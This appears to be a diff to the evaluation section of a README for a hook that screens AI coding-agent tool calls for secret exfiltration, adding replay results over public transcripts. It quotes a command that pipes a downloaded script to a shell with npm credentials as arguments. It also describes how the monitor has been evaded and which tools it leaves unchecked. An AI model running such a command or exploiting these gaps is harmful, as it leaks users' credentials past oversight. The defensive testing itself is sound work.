@@ -429,6 +429,7 @@ call that sends it out (rules RT001 to RT004, RT006). What was measured, and wha
 | Same, on commands it had not seen | 25 written after the code was frozen, run once ([sentry/holdout.json](sentry/holdout.json)) | 20 of 25 |
 | Does ordinary work stay quiet? | 28 commands written while building it (in-sample) | 28 of 28 quiet |
 | Same, on commands it had not seen | 25 written after the code was frozen, run once | 25 of 25 quiet |
+| How often does it ask during real work? | 571 public transcripts, 32,393 tool calls (9,367 checked) | 0 asks |
 | Time added to one tool call | 200 runs on a 4-core Linux container, Python 3.13 | median 40 ms, 95th percentile about 50 ms (a bare `python3` start is 12 ms of that) |
 
 - The five held-out misses: a file zipped and sent in the same command, a `for` loop over key files,
@@ -436,11 +437,19 @@ call that sends it out (rules RT001 to RT004, RT006). What was measured, and wha
   network (`curl ... | sh -s -- "$(cat ~/.npmrc)"`). The first four were fixed afterwards, with the
   held-out file kept as a regression test, so it now stops 24 of 25 and that number is in-sample. The
   fifth is left: what a downloaded script does with its arguments is outside what a tool-call hook sees.
-- **Not measured yet: how often it asks during real work.** The commands above were all written by the
-  author of the rules, which is the weakest kind of evidence for quietness. The honest test is replaying
-  real Claude Code transcripts (`sentry.py --replay`, counts only). The public transcript sets found are
-  on a host this run could not reach, and there were no local transcripts. Until that number exists,
-  "quiet in ordinary work" is a design goal, not a result.
+- **How often does it ask during real work? 0 times in 32,393 tool calls.** `sentry.py --replay` was run
+  over 571 public session transcripts in Claude Code's format, from 44 open datasets on Hugging Face
+  (tagged or named as agent traces or Claude Code sessions; one copy of each session file, files up to
+  15 MB, at most 60 per dataset). 9,367 of the calls were ones sentry checks before they run. 806 shell
+  commands sent something over the network, 470 of them to another machine, mostly `curl`. A secret
+  file was read in 28 transcripts, a secret value went on record in 6 of them (20 values), and 84
+  network commands ran after a secret had been read. None was stopped.
+- What that number does not show. Few of these sessions read a secret at all, so the rule that follows
+  a value across calls (RT003) met only those 84 commands. The sets mix real work with sessions made
+  to produce training data, and with other agents that write the same file format; only the tool named
+  `Bash` is read as a shell, so 2,738 calls to `bash`, `Shell` and `PowerShell` tools went unchecked.
+  The largest public set of real Claude Code sessions needs a signed-in account and was not used. The
+  replay cannot show true positives either: nobody in these transcripts was being attacked.
 - Not tested against a running Claude Code: how the permission prompt behaves in non-interactive and
   auto modes, whether a subagent shares its parent's session id, and the exact shape of each tool's
   result. The hook reads the result without assuming a shape and falls silent on anything unexpected.
